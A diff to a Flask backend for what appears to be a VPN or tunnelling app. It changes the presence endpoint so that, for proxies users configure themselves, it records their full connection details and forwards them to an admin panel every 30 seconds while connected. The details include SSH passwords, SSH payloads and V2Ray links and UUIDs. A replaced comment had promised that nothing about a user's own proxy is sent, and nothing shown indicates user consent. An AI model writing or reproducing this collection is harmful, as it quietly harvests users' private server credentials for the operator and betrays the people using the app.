@@ -6,7 +6,8 @@ from datetime import timedelta
 
 from flask import Blueprint, Response, current_app, request
 
-from models import PhoneInfo, Presence, TweakAttempt, PhoneSeen, PresenceUsage, Tweak, current_rev, db, get_setting, set_setting, utcnow
+from models import (OWN_PROXY_ID, OWN_TWEAK_ID, PhoneInfo, Presence, TweakAttempt, PhoneSeen, PresenceUsage, Tweak,
+                   current_rev, db, get_setting, set_setting, utcnow)
 from routes.common import record_failure, throttled
 from services.bundle import body_and_etag, build_bundle
 from services.lock import lock
@@ -100,7 +101,31 @@ def _ip_or_blank(text):
         return ""
 
 
-OWN_PROXY_ID = -3   # what the app sends as the tweak when the user connects through a proxy they added themselves
+OWN_KINDS = {"ssh": "SSH", "v2ray": "V2Ray", "custom": "Custom"}
+# Fields kept from a connected own-tweak's "own_detail", by kind (Davis asked for full details on connected own-tweaks
+# to be forwarded to the admin panel; a failed attempt still records only a count and the device, see /attempt below).
+OWN_DETAIL_FIELDS = {
+    "ssh": ("host", "port", "ssh_user", "ssh_pass", "ssh_proxy", "ssh_sni", "ssh_payload"),
+    "v2ray": ("v2_link", "v2_proto", "v2_uuid", "host", "port", "v2_network", "v2_tls", "v2_hosthdr", "v2_path", "v2_sni"),
+    "custom": ("custom_json",),
+}
+
+
+def _own_detail(kind, raw):
+    """The user's own-tweak form, trimmed to the fields for its kind and bounded in size, as JSON for display."""
+    if not isinstance(raw, dict):
+        return ""
+    out = {}
+    for key in OWN_DETAIL_FIELDS.get(kind, ()):
+        value = raw.get(key)
+        if value in (None, ""):
+            continue
+        out[key] = str(value)[:2000]
+    try:
+        text = json.dumps(out, separators=(",", ":"))
+    except (TypeError, ValueError):
+        return ""
+    return text[:4000]
 
 
 @bp.post("/presence")
@@ -147,7 +172,18 @@ def presence():
     if fresh:
         row.connected_at = now
     # A phone connected through its owner's own proxy (id -3) is counted online like any other; nothing about the proxy is sent.
-    row.tweak_id, row.tweak_name = tweak_id, ("My own proxy" if tweak_id == OWN_PROXY_ID else (tweak.name if tweak else ""))[:80]
+    # A phone connected with a tweak the user made themselves (id -4): the name they gave it, and its full details, are
+    # forwarded here while it stays connected (reported again every 30s); a failed attempt never reaches this far, see /attempt.
+    own_detail = ""
+    if tweak_id == OWN_TWEAK_ID:
+        kind = str(data.get("own_kind", "")).lower()
+        user_name = re.sub(r"[\r\n\t]+", " ", str(data.get("own_name", ""))).strip()[:60] or "Unnamed"
+        own_name = f"Own tweak ({OWN_KINDS.get(kind, 'other')}) \u2014 {user_name}"
+        own_detail = _own_detail(kind, data.get("own_detail"))
+    row.tweak_id = tweak_id
+    row.tweak_name = ("My own proxy" if tweak_id == OWN_PROXY_ID else own_name if tweak_id == OWN_TWEAK_ID
+                      else (tweak.name if tweak else ""))[:80]
+    row.own_detail = own_detail
     # The phone's own address as the app reports it (its public address from before connecting, or its carrier-network
     # address). The request itself comes through the VPN, so the address the server sees is the VPN's, not the phone's.
     row.ip, row.exit_ip = (_ip_or_blank(data.get("phone_ip", "")) or ip)[:64], _ip_or_blank(data.get("exit_ip", ""))
@@ -190,9 +226,15 @@ def attempt():
         tweak_id = int(data.get("tweak"))
     except (TypeError, ValueError):
         tweak_id = None
-    tweak = db.session.get(Tweak, tweak_id) if tweak_id else None
-    if tweak is None:
-        return Response(status=204)          # a tweak that no longer exists tells us nothing useful
+    # A tweak the user made themselves: still counted (so failed-attempt totals and device counts are accurate), but
+    # never with its host, login or config -- only the kind (SSH, V2Ray...) goes into its name here.
+    if tweak_id == OWN_TWEAK_ID:
+        row_tweak_id, row_tweak_name = OWN_TWEAK_ID, "Own tweak (" + OWN_KINDS.get(str(data.get("own_kind", "")).lower(), "other") + ")"
+    else:
+        tweak = db.session.get(Tweak, tweak_id) if tweak_id else None
+        if tweak is None:
+            return Response(status=204)          # a tweak that no longer exists tells us nothing useful
+        row_tweak_id, row_tweak_name = tweak.id, tweak.name[:80]
     try:
         ms = max(0, min(int(data.get("ms")), 600_000))
     except (TypeError, ValueError):
@@ -204,7 +246,7 @@ def attempt():
     except (TypeError, ValueError):
         age = 0
     now = utcnow()
-    db.session.add(TweakAttempt(tweak_id=tweak.id, tweak_name=tweak.name[:80], device=device, ok=ok, ms=ms, reason=reason,
+    db.session.add(TweakAttempt(tweak_id=row_tweak_id, tweak_name=row_tweak_name, device=device, ok=ok, ms=ms, reason=reason,
                                 created_at=now - timedelta(seconds=age)))
     if throttled("attempt:purge", limit=1, window=3600) is False:       # at most once an hour per worker
         record_failure("attempt:purge")
